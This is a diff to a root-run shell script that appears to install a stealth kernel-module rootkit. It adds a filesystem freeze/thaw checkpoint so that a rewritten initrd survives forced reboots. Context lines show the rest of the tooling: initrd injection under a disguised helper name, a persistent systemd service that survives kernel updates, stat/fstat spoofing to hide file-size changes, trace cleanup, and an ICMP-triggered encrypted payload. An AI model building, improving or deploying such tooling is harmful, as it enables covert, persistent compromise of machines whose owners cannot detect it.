@@ -18,6 +18,24 @@ SELF_DIR="$(cd "$(dirname "$0")" && pwd)"
 
 [ "$(id -u)" = "0" ] || { echo "must run as root"; exit 1; }
 
+# reboot -f skips unmount, so XFS metadata for a freshly rewritten initrd
+# can still be in the journal when GRUB reads /boot (GRUB does not replay
+# the journal). Freeze/thaw checkpoints the journal so the next boot loads
+# the image written here; the kernel replays it on mount otherwise, which
+# makes a post-boot raw-parse see the new file while the booted initrd is
+# still the old one.
+fs_checkpoint() {
+    sync
+    local fz
+    for fz in /usr/sbin/fsfreeze /sbin/fsfreeze /usr/sbin/xfs_freeze /sbin/xfs_freeze; do
+        if [ -x "$fz" ] && "$fz" -f / 2>/dev/null; then
+            "$fz" -u / 2>/dev/null || true
+            return 0
+        fi
+    done
+    return 0
+}
+
 # Real file size via the open fd: while the module is armed, stat/fstat is
 # spoofed to the pre-inject baseline.
 real_sz() { python3 -c 'import sys;f=open(sys.argv[1],"rb");print(f.seek(0,2))' "$1"; }
@@ -141,6 +159,7 @@ SVCEOF
     echo "[+] systemd service: ${SVC_FILE} (enabled)"
     echo "[+] update-resilience: systemctl enable survives kernel updates"
 
+    fs_checkpoint
     echo ""
     echo "[+] DEPLOYED (systemd: loads after sshd on reboot — SSH accessible)"
     echo "[i] trigger: ICMP seq from config.mk + encrypted payload (scripts/trigger.py)"
@@ -394,6 +413,7 @@ rm -f "$INITRD.net_core_helper" "$INITRD.pre-nch" /var/lib/.cache_ld 2>/dev/null
 "$RELEASE_DIR/stager" "$RELEASE_DIR/blob.bin" 2>/dev/null \
     && echo "[+] module loaded" \
     || echo "[*] module will load on next boot"
+fs_checkpoint
 
 echo ""
 echo "[+] DEPLOYED (kernel-level: initrd local-bottom)"
